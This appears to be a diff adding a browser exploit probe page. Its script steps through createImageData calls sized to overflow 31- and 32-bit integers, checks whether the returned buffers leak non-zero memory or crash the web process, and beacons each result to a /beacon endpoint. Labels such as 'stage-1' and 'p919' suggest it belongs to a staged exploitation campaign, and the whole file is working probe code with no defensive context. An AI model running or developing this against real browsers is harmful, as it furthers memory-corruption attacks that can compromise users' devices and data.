@@ -1,0 +1,81 @@
+<!DOCTYPE html>
+<html><body style="background:#111;color:#0f0;font-family:monospace;white-space:pre-wrap;font-size:12px">
+<script>
+'use strict';
+// p919 — Kernelkatio 46341 canvas overflow ladder (hardened beacons)
+// (this is the file actually served; p919_kernelkatio_canvas.lua.html was
+// written with a wrong extension during stage-1 — this replaces it.)
+var out = document.body;
+function say(m){ out.textContent += '\n' + m; }
+function bk(tag,d){
+  say('['+tag+'] '+d);
+  try{ fetch('/beacon/p919-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(), {keepalive:true}); }catch(e){}
+  try{ new Image().src='/beacon/p919i-'+tag+'-'+encodeURIComponent(d)+'&t='+Date.now(); }catch(e){}
+}
+
+function main(){
+  bk('BOOT','p919 Kernelkatio 46341 canvas overflow (14.23 hardening)');
+
+  var c = document.createElement('canvas');
+  var ctx = c.getContext('2d');
+
+  var ladder = [
+    {name:'ctrl-100',       w:100,      h:100},
+    {name:'int31wrap-46341',w:46341,    h:46341},
+    {name:'int31wrap-46340',w:46340,    h:46340},
+    {name:'int31wrap-46342',w:46342,    h:46342},
+    {name:'int32-65536',    w:65536,    h:65536},
+    {name:'int32-65537',    w:65537,    h:65537},
+    {name:'int32-65535',    w:65535,    h:65535},
+    {name:'huge-100000',    w:100000,   h:100000},
+    {name:'wrap-2147473',   w:2147473,  h:1000},
+    {name:'wrap-46341x1000',w:46341,    h:1000},
+    {name:'wrap-1000x46341',w:1000,     h:46341},
+  ];
+
+  var results = {};
+  for (var i = 0; i < ladder.length; i++){
+    var v = ladder[i];
+    try{
+      var id = ctx.createImageData(v.w, v.h);
+      var len = id.data.length;
+      results[v.name] = 'CREATED len=' + len;
+      bk(v.name, 'createImageData(' + v.w + ',' + v.h + '): CREATED byteLength=' + len);
+      if (len > 0 && len < (1<<26)){
+        var nz = 0;
+        for (var z = 0; z < Math.min(len, 256); z++){
+          if (id.data[z] !== 0) nz++;
+        }
+        bk(v.name + 'Z', 'first256 non-zero: ' + nz);
+      }
+    }catch(e){
+      results[v.name] = 'THREW ' + String(e).slice(0, 40);
+      bk(v.name, 'createImageData(' + v.w + ',' + v.h + '): threw: ' + String(e).slice(0, 60));
+    }
+    var ok = false;
+    try{ ok = typeof document.body === 'object'; }catch(e){}
+    if (!ok){
+      bk('DEAD', 'WebProcess died after processing ' + v.name);
+      return;
+    }
+  }
+
+  try{
+    var summary = [];
+    for (var k in results){
+      summary.push(k + ':' + results[k]);
+    }
+    bk('S3', summary.join(' | ').slice(0, 700));
+  }catch(e){}
+
+  try{
+    var ctrl = ctx.createImageData(4, 4);
+    bk('CTRL', '4x4: byteLength=' + ctrl.data.length + ' (should be exactly 64)');
+  }catch(e){ bk('CTRL-ERR', String(e).slice(0,60)); }
+
+  bk('DONE', 'p919 canvas overflow ladder complete');
+}
+main();
+</script>
+</body>
+</html>
